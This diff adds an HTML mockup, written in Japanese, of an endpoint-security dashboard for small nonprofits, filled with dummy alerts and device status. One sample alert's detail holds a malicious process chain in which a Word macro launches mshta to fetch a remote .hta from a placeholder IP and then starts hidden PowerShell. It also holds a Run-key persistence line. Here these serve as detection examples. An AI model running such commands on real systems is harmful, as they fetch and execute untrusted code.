@@ -1,0 +1,371 @@
+<!doctype html>
+<html lang="ja" data-theme="light">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>sheepdog — 利用団体向け画面 (mockup)</title>
+<style>
+:root{
+  color-scheme:light;
+  --bg:#f3f6f6;--panel:#ffffff;--panel2:#f7fafa;--fg:#14201f;--mut:#5a6b6a;--line:#dbe4e3;
+  --brand:#009B9A;--brand-ink:#007170;--brand-soft:#e1f3f2;--btn-bg:#007E7D;--btn-fg:#ffffff;
+  --hi-bg:#fde7e9;--hi-fg:#b0202e;--hi:#d93a48;
+  --md-bg:#fff0d2;--md-fg:#855600;--md:#d99a00;
+  --ok:#1a7f3c;--bad:#b0202e;
+  --dot-ok:#1f9d4d;--dot-wait:#d99a00;--dot-bad:#d93a48;--dot-off:#8b9998;
+  --side:#0b2c2c;--side-fg:#cfe3e2;--side-mut:#7fa3a2;
+}
+:root[data-theme="dark"]{
+  color-scheme:dark;
+  --bg:#0d1314;--panel:#151d1e;--panel2:#1a2425;--fg:#e4ecec;--mut:#8fa3a2;--line:#253233;
+  --brand:#009B9A;--brand-ink:#4fd1cf;--brand-soft:#0f3534;--btn-bg:#009B9A;--btn-fg:#031a1a;
+  --hi-bg:#4a1620;--hi-fg:#ff8a9b;--hi:#e5596a;
+  --md-bg:#40340f;--md-fg:#ffcf6b;--md:#d9a11a;
+  --ok:#5fd38d;--bad:#ff8a9b;
+  --dot-ok:#3fbf6c;--dot-wait:#e0ae2e;--dot-bad:#e5596a;--dot-off:#6f8281;
+}
+*{box-sizing:border-box}
+body{margin:0;font:15px/1.6 system-ui,-apple-system,"Segoe UI",sans-serif;background:var(--bg);color:var(--fg)}
+a{color:var(--brand-ink)}
+button{font:inherit;cursor:pointer}
+:focus-visible{outline:2px solid var(--brand);outline-offset:2px}
+.mock{background:var(--side);color:var(--side-mut);text-align:center;font-size:12px;padding:3px}
+.app{display:grid;grid-template-columns:208px minmax(0,1fr)}
+
+.side{background:var(--side);color:var(--side-fg);padding:14px 10px;display:flex;flex-direction:column;gap:4px;position:sticky;top:0;height:100vh;align-self:start}
+.logo{display:flex;align-items:center;gap:10px;padding:4px 8px 16px;font-weight:700;font-size:16px;color:#fff}
+.logo i{width:22px;height:22px;border-radius:6px;background:var(--brand);display:block}
+.nav{display:flex;align-items:center;gap:10px;width:100%;padding:10px;border:0;border-left:3px solid transparent;border-radius:6px;background:none;color:var(--side-fg);text-align:left}
+.nav:hover{background:rgba(255,255,255,.06)}
+.nav.on{background:rgba(0,155,154,.28);border-left-color:var(--brand);color:#fff;font-weight:600}
+.nav svg{width:18px;height:18px;flex:none;stroke:currentColor;fill:none;stroke-width:1.6;stroke-linecap:round;stroke-linejoin:round}
+.nav .n{margin-left:auto;font-size:12px;background:var(--hi);border-radius:10px;padding:0 7px;color:#fff}
+.side .foot{margin-top:auto;padding:10px;border-top:1px solid rgba(255,255,255,.1);font-size:12px;color:var(--side-mut)}
+.side .foot b{display:block;color:var(--side-fg);font-weight:600}
+
+.top{display:flex;align-items:center;gap:12px;padding:12px 24px;background:var(--panel);border-bottom:1px solid var(--line)}
+.top h1{font-size:18px;margin:0}
+.top .sp{margin-left:auto}
+main{padding:20px 24px 48px;max-width:1060px}
+
+.card{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:18px;margin-bottom:16px}
+.card h2{font-size:15px;margin:0 0 10px}
+.muted{color:var(--mut)} .small{font-size:13px}
+.btn{padding:10px 16px;background:var(--btn-bg);color:var(--btn-fg);border:0;border-radius:8px;font-weight:700}
+.ghost{padding:9px 15px;background:none;color:var(--fg);border:1px solid var(--line);border-radius:8px;font-weight:600}
+.danger{padding:10px 16px;background:var(--hi);color:#fff;border:0;border-radius:8px;font-weight:700}
+.link{background:none;border:0;padding:0;color:var(--brand-ink);text-decoration:underline}
+.row{display:flex;gap:10px;flex-wrap:wrap;align-items:center}
+
+.hero{border-radius:14px;padding:20px 22px;margin-bottom:16px;border:1px solid var(--c);background:var(--b);display:flex;gap:16px;align-items:center;flex-wrap:wrap}
+.hero.warn{--c:var(--hi);--b:var(--hi-bg)} .hero.ok{--c:var(--brand);--b:var(--brand-soft)}
+.hero .big{font-size:20px;font-weight:700;line-height:1.4}
+.hero .sp{margin-left:auto}
+
+.tiles{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:14px;margin-bottom:16px}
+.tile{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:14px 16px}
+.tile .l{color:var(--mut);font-size:13px}
+.tile .v{font-size:24px;font-weight:600;line-height:1.3}
+.tile .s{color:var(--mut);font-size:13px}
+.meter{height:8px;border-radius:8px;background:color-mix(in srgb,var(--brand) 22%,var(--panel));margin-top:8px;overflow:hidden}
+.meter i{display:block;height:100%;background:var(--brand);border-radius:8px}
+
+.todo{list-style:none;margin:0;padding:0}
+.todo li{display:flex;gap:12px;align-items:center;padding:12px 0;border-bottom:1px solid var(--line);flex-wrap:wrap}
+.todo li:last-child{border-bottom:0;padding-bottom:0}
+.todo .w{flex:1;min-width:220px}
+.lv{display:inline-block;padding:1px 9px;border-radius:20px;font-size:12px;font-weight:700;white-space:nowrap}
+.lv.high{background:var(--hi-bg);color:var(--hi-fg)} .lv.mid{background:var(--md-bg);color:var(--md-fg)}
+.lv.info{background:var(--brand-soft);color:var(--brand-ink)}
+.st{display:inline-flex;align-items:center;gap:6px;white-space:nowrap}
+.st::before{content:"";width:9px;height:9px;border-radius:50%;background:var(--d)}
+.st.ok{--d:var(--dot-ok)} .st.wait{--d:var(--dot-wait)} .st.bad{--d:var(--dot-bad)} .st.off{--d:var(--dot-off)}
+
+.tl{list-style:none;margin:0;padding:0}
+.tl li{display:grid;grid-template-columns:96px 1fr;gap:12px;padding:8px 0;border-bottom:1px solid var(--line)}
+.tl li:last-child{border-bottom:0}
+.tl time{color:var(--mut);font-size:13px}
+
+.split{display:grid;grid-template-columns:320px minmax(0,1fr);gap:16px;align-items:start}
+.alist{list-style:none;margin:0;padding:0}
+.alist li{padding:12px;border:1px solid var(--line);border-radius:10px;margin-bottom:8px;cursor:pointer;background:var(--panel)}
+.alist li.sel{border-color:var(--brand);background:var(--brand-soft)}
+.alist .t{font-weight:600}
+.sec{margin:14px 0 0}
+.sec h3{font-size:13px;color:var(--mut);margin:0 0 4px;font-weight:600}
+.sec p{margin:0}
+.done{border:1px solid var(--line);border-radius:10px;padding:12px;background:var(--panel2);margin-top:14px}
+details{margin-top:16px;border-top:1px solid var(--line);padding-top:12px}
+summary{cursor:pointer;color:var(--brand-ink);font-weight:600}
+.chain{font-family:ui-monospace,Consolas,monospace;font-size:13px;background:var(--panel2);border:1px solid var(--line);border-radius:8px;padding:10px;margin-top:10px;overflow-wrap:anywhere}
+
+table{width:100%;border-collapse:collapse}
+th,td{text-align:left;padding:10px;border-bottom:1px solid var(--line);vertical-align:middle}
+th{color:var(--mut);font-weight:600;font-size:13px;white-space:nowrap}
+tbody tr:last-child td{border-bottom:0}
+td button{white-space:nowrap}
+.steps{counter-reset:s;list-style:none;margin:0;padding:0}
+.steps li{counter-increment:s;padding:6px 0 6px 34px;position:relative}
+.steps li::before{content:counter(s);position:absolute;left:0;top:6px;width:24px;height:24px;border-radius:50%;background:var(--brand-soft);color:var(--brand-ink);font-weight:700;font-size:13px;display:flex;align-items:center;justify-content:center}
+.code{font-family:ui-monospace,Consolas,monospace;background:var(--panel2);border:1px dashed var(--line);border-radius:8px;padding:6px 12px;display:inline-block;letter-spacing:1px}
+.two{display:grid;grid-template-columns:1fr 1fr;gap:16px;align-items:start}
+.kv{display:grid;grid-template-columns:130px 1fr;gap:8px 12px;margin:0}
+.kv dt{color:var(--mut)} .kv dd{margin:0}
+.sw{display:inline-block;width:38px;height:20px;border-radius:10px;background:var(--dot-off);position:relative;vertical-align:middle;flex:none}
+.sw::after{content:"";position:absolute;top:2px;left:2px;width:16px;height:16px;border-radius:50%;background:#fff}
+.sw.on{background:var(--brand)} .sw.on::after{left:20px}
+ul.plain{margin:0;padding-left:18px}
+.screen{display:none} .screen.on{display:block}
+
+@media (max-width:760px){
+  .app{display:block}
+  .side{position:fixed;top:auto;bottom:0;left:0;right:0;height:auto;flex-direction:row;padding:4px;z-index:5;gap:0}
+  .logo,.side .foot{display:none}
+  .nav{flex-direction:column;gap:2px;font-size:11px;padding:6px 2px;border-left:0;border-top:3px solid transparent;justify-content:center;text-align:center;position:relative}
+  .nav.on{border-top-color:var(--brand)}
+  .nav .n{position:absolute;top:2px;right:18%;margin:0}
+  .top{padding:10px 14px} main{padding:14px 14px 96px}
+  .tiles,.split,.two{grid-template-columns:1fr}
+  .hero .sp{margin-left:0;width:100%} .hero .sp .btn{width:100%}
+  .tl li{grid-template-columns:1fr;gap:0}
+  th,td{padding:10px 6px} td .danger,td .ghost{padding:8px 10px}
+  .hide-s{display:none}
+}
+</style>
+</head>
+<body>
+<div class="mock">モックアップ: 利用団体(NPO・中小規模の組織)の担当者が見る画面。表示データはすべてダミー</div>
+<div class="app">
+
+<aside class="side">
+  <div class="logo"><i></i>sheepdog</div>
+  <button class="nav on" data-s="home"><svg viewBox="0 0 18 18"><path d="M3 8.5 9 3l6 5.5V15H3z"/><path d="M7.5 15v-4h3v4"/></svg>ホーム</button>
+  <button class="nav" data-s="alerts"><svg viewBox="0 0 18 18"><path d="M9 2.5 16 15H2z"/><path d="M9 7.5v3.5M9 13v.2"/></svg>お知らせ<span class="n">1</span></button>
+  <button class="nav" data-s="pcs"><svg viewBox="0 0 18 18"><rect x="2.5" y="3.5" width="13" height="8.5"/><path d="M6.5 15.5h5M9 12v3.5"/></svg>パソコン</button>
+  <button class="nav" data-s="settings"><svg viewBox="0 0 18 18"><path d="M2.5 5.5h13M2.5 12.5h13"/><circle cx="6.5" cy="5.5" r="1.8"/><circle cx="11.5" cy="12.5" r="1.8"/></svg>設定</button>
+  <div class="foot"><b>NPO 法人 みなと相談室</b>sato@example.org(管理者)</div>
+</aside>
+
+<div>
+  <div class="top">
+    <h1 id="ttl">ホーム</h1>
+    <button class="ghost sp" id="theme">ダーク表示</button>
+  </div>
+  <main>
+
+  <!-- ============ Home ============ -->
+  <section class="screen on" id="home">
+    <div class="hero warn" id="hero">
+      <div>
+        <div class="big" id="heroT">対応が必要なことが 1 件あります</div>
+        <div id="heroS">鈴木さんのパソコンで、ウイルス感染のおそれがある動きが見つかりました。</div>
+      </div>
+      <div class="sp" id="heroB"><button class="btn" data-s="alerts">内容を見て対応する</button></div>
+    </div>
+    <p class="small muted" style="margin:-8px 0 16px">モックアップ用: <button class="link" id="flip">「問題なし」のときの表示に切り替える</button></p>
+
+    <div class="tiles">
+      <div class="tile"><div class="l">守られているパソコン</div><div class="v" id="pcV">12 / 14 台</div>
+        <div class="meter" id="pcM" role="progressbar" aria-valuenow="12" aria-valuemin="0" aria-valuemax="14" aria-label="14 台中 12 台が保護中"><i style="width:85.7%"></i></div>
+        <div class="s" id="pcS">2 台は確認が必要です</div></div>
+      <div class="tile"><div class="l">今月のお知らせ</div><div class="v">3 件</div><div class="s" id="alS">対応済み 2 · 未対応 1</div></div>
+      <div class="tile"><div class="l">検知ルール</div><div class="v">最新です</div><div class="s">12 月 24 日に自動で更新</div></div>
+    </div>
+
+    <div class="card">
+      <h2>やること</h2>
+      <p class="muted" id="todoNone" style="margin:0" hidden>いま必要な対応はありません。</p>
+      <ul class="todo" id="todo">
+        <li><span class="lv high">重要</span><div class="w"><b>鈴木さんのパソコンの不審な動きを確認する</b><div class="small muted">今日 16:31 · 判断が必要です</div></div><button class="btn" data-s="alerts">対応する</button></li>
+        <li><span class="lv mid">確認</span><div class="w"><b>事務所の共用パソコンから 6 日間連絡がありません</b><div class="small muted">電源が入っていないだけなら問題ありません。使っていない場合は一覧から外せます。</div></div><button class="ghost" data-s="pcs">パソコンを見る</button></li>
+        <li><span class="lv mid">確認</span><div class="w"><b>田中さんのパソコンの再起動が必要です</b><div class="small muted">新しい検知ルールが、再起動するまで反映されません。</div></div><button class="ghost">田中さんにメールで知らせる</button></li>
+      </ul>
+    </div>
+
+    <div class="two">
+      <div class="card">
+        <h2>最近あったこと</h2>
+        <ul class="tl">
+          <li><time>今日 16:31</time><div>鈴木さんのパソコンで不審な動きを検知 <span class="st wait" id="tlS">対応待ち</span></div></li>
+          <li><time>12 月 24 日</time><div>検知ルールを更新しました(自動)</div></li>
+          <li><time>12 月 22 日</time><div>高橋さんのパソコンを追加しました</div></li>
+          <li><time>12 月 20 日</time><div>佐藤さんのパソコンで大量のファイル書き換えを自動で止めました <span class="st ok">確認済み</span></div></li>
+        </ul>
+      </div>
+      <div class="card">
+        <h2>12 月のまとめ</h2>
+        <dl class="kv">
+          <dt>守ったパソコン</dt><dd>14 台</dd>
+          <dt>お知らせ</dt><dd>3 件(重要 1、確認 2)</dd>
+          <dt>自動で止めた動き</dt><dd>1 件</dd>
+          <dt>ルールの更新</dt><dd>3 回(すべて自動)</dd>
+        </dl>
+        <p class="small muted" style="margin:12px 0">理事会や助成元への報告に使える形でまとめます。</p>
+        <button class="ghost">報告書(PDF)を作る</button>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ Notices ============ -->
+  <section class="screen" id="alerts">
+    <div class="split">
+      <ul class="alist" id="alist"></ul>
+      <div class="card" id="adetail" aria-live="polite"></div>
+    </div>
+  </section>
+
+  <!-- ============ PCs ============ -->
+  <section class="screen" id="pcs">
+    <div class="card">
+      <h2>パソコン(14 台のうち 7 台を表示)</h2>
+      <table>
+        <thead><tr><th>使っている人</th><th class="hide-s">パソコン名</th><th>状態</th><th class="hide-s">最後の連絡</th><th></th></tr></thead>
+        <tbody>
+          <tr><td>鈴木</td><td class="hide-s muted">NOTE-203</td><td><span class="st bad">不審な動きあり</span></td><td class="hide-s muted">たった今</td><td><button class="danger"><span class="hide-s">ネットワークから</span>切り離す</button></td></tr>
+          <tr><td>田中</td><td class="hide-s muted">NOTE-077</td><td><span class="st wait">再起動が必要</span></td><td class="hide-s muted">3 分前</td><td><button class="ghost">知らせる</button></td></tr>
+          <tr><td>共用(事務所)</td><td class="hide-s muted">DESK-014</td><td><span class="st off">6 日間連絡なし</span></td><td class="hide-s muted">12 月 18 日</td><td><button class="ghost"><span class="hide-s">一覧から</span>外す</button></td></tr>
+          <tr><td>佐藤</td><td class="hide-s muted">NOTE-101</td><td><span class="st ok">守られています</span></td><td class="hide-s muted">1 分前</td><td></td></tr>
+          <tr><td>高橋</td><td class="hide-s muted">NOTE-118</td><td><span class="st ok">守られています</span></td><td class="hide-s muted">2 分前</td><td></td></tr>
+          <tr><td>伊藤</td><td class="hide-s muted">NOTE-095</td><td><span class="st ok">守られています</span></td><td class="hide-s muted">昨日 18:40</td><td></td></tr>
+          <tr><td>渡辺</td><td class="hide-s muted">DESK-002</td><td><span class="st ok">守られています</span></td><td class="hide-s muted">5 分前</td><td></td></tr>
+        </tbody>
+      </table>
+      <p class="small muted" style="margin:12px 0 0">「ネットワークから切り離す」を押すと、そのパソコンはインターネットにも社内にもつながらなくなります。sheepdog との通信だけは残るので、この画面から元に戻せます。</p>
+    </div>
+
+    <div class="card">
+      <h2>パソコンを追加する</h2>
+      <ol class="steps">
+        <li>追加したいパソコンで、インストーラをダウンロードして実行します。 <button class="ghost">インストーラをダウンロード</button></li>
+        <li>画面に出る入力欄に、この登録コードを入れます。 <span class="code">XXXX-XXXX-XXXX</span> <span class="small muted">24 時間有効</span></li>
+        <li>数分でこの一覧に表示されます。表示されたら完了です。</li>
+      </ol>
+    </div>
+  </section>
+
+  <!-- ============ Settings ============ -->
+  <section class="screen" id="settings">
+    <div class="two">
+      <div class="card">
+        <h2>知らせを受け取る人</h2>
+        <dl class="kv">
+          <dt>重要なお知らせ</dt><dd>すぐにメール: sato@example.org、suzuki@example.org</dd>
+          <dt>それ以外</dt><dd>週 1 回まとめてメール(月曜の朝)</dd>
+        </dl>
+        <p style="margin:12px 0 0"><button class="ghost">変更する</button></p>
+      </div>
+      <div class="card">
+        <h2>この画面を使える人</h2>
+        <dl class="kv">
+          <dt>管理者</dt><dd>佐藤、鈴木(対応と設定の変更ができます)</dd>
+          <dt>見るだけ</dt><dd>田中</dd>
+        </dl>
+        <p style="margin:12px 0 0"><button class="ghost">人を追加する</button></p>
+      </div>
+    </div>
+
+    <div class="card">
+      <h2>集めている情報</h2>
+      <div class="two">
+        <div><b>集めるもの</b>
+          <ul class="plain"><li>起動したプログラムの名前と、その起動のしかた</li><li>プログラムが接続した先のアドレス</li><li>システムの重要な設定の変更</li></ul></div>
+        <div><b>集めないもの</b>
+          <ul class="plain"><li>文書やメールの中身</li><li>閲覧したページの内容、入力した文字</li><li>画面の画像、カメラ、マイク</li></ul></div>
+      </div>
+    </div>
+
+    <div class="card">
+      <h2>AI による分析</h2>
+      <div class="row"><span class="sw on" role="switch" aria-checked="true" aria-label="AI による分析"></span><b>使う</b></div>
+      <p style="margin:10px 0 0">お知らせの内容を分かりやすい文章にし、対応のおすすめを付けるために、検知した情報を AI(Claude)に送ります。送る前に、パソコン名と人の名前は別の記号に置き換えます。オフにすると、お知らせは技術的な表示だけになります。</p>
+    </div>
+
+    <div class="card">
+      <h2>ご利用中のプラン</h2>
+      <dl class="kv">
+        <dt>プラン</dt><dd>一般 NPO 向け · 14 台</dd>
+        <dt>次回の更新</dt><dd>2027 年 4 月 1 日</dd>
+        <dt>困ったとき</dt><dd><button class="link">sheepdog サポートに相談する</button></dd>
+      </dl>
+    </div>
+  </section>
+
+  </main>
+</div>
+</div>
+
+<script>
+var A=[
+ {who:'鈴木',pc:'NOTE-203',lv:'high',lvt:'重要',t:'ウイルス感染のおそれがある動き',at:'今日 16:31',st:'wait',stt:'対応待ち',
+  what:'Word の文書を開いた直後に、その文書が外部のサイトからプログラムを取り込んで実行しようとしました。',
+  why:'メールの添付ファイルからウイルスが入り込むときの典型的な流れです。放っておくと、情報が抜き取られたり、ファイルが使えなくなったりするおそれがあります。',
+  did:'まだ何も止めていません。判断をお願いします。',
+  todo:'このパソコンをネットワークから切り離したうえで、鈴木さんに「直前に開いたファイルは何か」を確認してください。',
+  chain:'WINWORD.EXE(請求書.docm)\n  → mshta.exe http://203.0.113.24/u.hta\n    → powershell.exe -w hidden …',rule:'Office から mshta でリモートスクリプト実行 · T1218.005'},
+ {who:'佐藤',pc:'NOTE-101',lv:'high',lvt:'重要',t:'大量のファイル書き換えを自動で止めました',at:'12 月 20 日 11:02',st:'ok',stt:'対応済み',
+  what:'短い時間に数百個のファイルの名前が書き換えられました。',
+  why:'ファイルを人質に取るウイルス(ランサムウェア)と同じ動きです。',
+  did:'書き換えをしていたプログラムを自動で止めました。',
+  todo:'',done:'佐藤さんが 12 月 20 日に確認: バックアップソフトの動作だったため「問題ない操作」と記録しました。同じソフトでは今後お知らせしません。',
+  chain:'backup-tool.exe → 412 files renamed in 30s',rule:'ランサムウェア様の大量リネーム · T1486'},
+ {who:'高橋',pc:'NOTE-118',lv:'mid',lvt:'確認',t:'パソコン起動時に動くプログラムが追加されました',at:'12 月 22 日 09:44',st:'ok',stt:'対応済み',
+  what:'パソコンを起動するたびに自動で動くプログラムが新しく登録されました。',
+  why:'ウイルスが居座るためによく使う方法ですが、普通のソフトのインストールでも起こります。',
+  did:'止めていません(お知らせのみ)。',
+  todo:'',done:'鈴木さんが 12 月 22 日に確認: 会計ソフトのインストールだったため「問題ない操作」と記録しました。',
+  chain:'reg add HKCU\\…\\Run /v AcctUpdater',rule:'Run キーへの書き込み · T1547.001'}
+];
+var al=document.getElementById('alist'), ad=document.getElementById('adetail');
+function pickA(i){
+  var a=A[i];
+  [].forEach.call(al.children,function(li,k){li.classList.toggle('sel',k===i)});
+  var act=a.st==='wait'
+    ? '<div class="sec"><h3>おすすめの対応</h3><p>'+a.todo+'</p></div>'+
+      '<div class="row" style="margin-top:14px"><button class="danger">ネットワークから切り離す</button><button class="ghost">問題ない操作だった</button><button class="ghost">sheepdog サポートに相談する</button></div>'+
+      '<p class="small muted" style="margin:10px 0 0">切り離しはこの画面からいつでも元に戻せます。迷ったら先に切り離してください。</p>'
+    : '<div class="done"><b>対応済み</b><div>'+a.done+'</div></div>';
+  ad.innerHTML='<div class="row"><span class="lv '+a.lv+'">'+a.lvt+'</span><span class="st '+a.st+'">'+a.stt+'</span><span class="muted small">'+a.at+'</span></div>'+
+    '<h2 style="font-size:18px;margin:8px 0 2px">'+a.t+'</h2><div class="muted">'+a.who+'さんのパソコン('+a.pc+')</div>'+
+    '<div class="sec"><h3>何が起きたか</h3><p>'+a.what+'</p></div>'+
+    '<div class="sec"><h3>なぜ注意が必要か</h3><p>'+a.why+'</p></div>'+
+    '<div class="sec"><h3>sheepdog がしたこと</h3><p>'+a.did+'</p></div>'+act+
+    '<details><summary>くわしい情報(専門家に相談するとき用)</summary><div class="small muted" style="margin-top:8px">検知ルール: '+a.rule+'</div><div class="chain">'+a.chain.replace(/\n/g,'<br>').replace(/  /g,'&nbsp;&nbsp;')+'</div></details>';
+}
+A.forEach(function(a,i){
+  var li=document.createElement('li'); li.tabIndex=0;
+  li.innerHTML='<div class="row"><span class="lv '+a.lv+'">'+a.lvt+'</span><span class="st '+a.st+'">'+a.stt+'</span></div><div class="t">'+a.t+'</div><div class="small muted">'+a.who+'さん · '+a.at+'</div>';
+  li.addEventListener('click',function(){pickA(i)});
+  li.addEventListener('keydown',function(e){if(e.key==='Enter')pickA(i)});
+  al.appendChild(li);
+});
+pickA(0);
+var T={home:'ホーム',alerts:'お知らせ',pcs:'パソコン',settings:'設定'};
+function show(id){
+  document.querySelectorAll('.screen').forEach(function(s){s.classList.toggle('on',s.id===id)});
+  document.querySelectorAll('.nav').forEach(function(b){b.classList.toggle('on',b.dataset.s===id)});
+  document.getElementById('ttl').textContent=T[id]; window.scrollTo(0,0);
+}
+document.addEventListener('click',function(e){var b=e.target.closest('[data-s]'); if(b) show(b.dataset.s)});
+document.getElementById('theme').addEventListener('click',function(){
+  var r=document.documentElement, d=r.dataset.theme==='dark';
+  r.dataset.theme=d?'light':'dark'; this.textContent=d?'ダーク表示':'ライト表示';
+});
+var okState=false;
+document.getElementById('flip').addEventListener('click',function(){
+  okState=!okState;
+  document.getElementById('hero').className='hero '+(okState?'ok':'warn');
+  document.getElementById('heroT').textContent=okState?'問題は見つかっていません':'対応が必要なことが 1 件あります';
+  document.getElementById('heroS').textContent=okState?'14 台すべてが守られています。最後の確認は 1 分前です。':'鈴木さんのパソコンで、ウイルス感染のおそれがある動きが見つかりました。';
+  document.getElementById('heroB').innerHTML=okState?'':'<button class="btn" data-s="alerts">内容を見て対応する</button>';
+  document.getElementById('pcV').textContent=okState?'14 / 14 台':'12 / 14 台';
+  document.getElementById('pcS').textContent=okState?'すべて守られています':'2 台は確認が必要です';
+  var m=document.getElementById('pcM'); m.setAttribute('aria-valuenow',okState?14:12); m.firstElementChild.style.width=okState?'100%':'85.7%';
+  document.getElementById('alS').textContent=okState?'対応済み 3 · 未対応 0':'対応済み 2 · 未対応 1';
+  document.getElementById('todo').hidden=okState; document.getElementById('todoNone').hidden=!okState;
+  document.querySelector('.nav .n').hidden=okState;
+  var tl=document.getElementById('tlS'); tl.className='st '+(okState?'ok':'wait'); tl.textContent=okState?'確認済み':'対応待ち';
+  this.textContent=okState?'「対応が必要」のときの表示に切り替える':'「問題なし」のときの表示に切り替える';
+});
+</script>
+</body>
+</html>
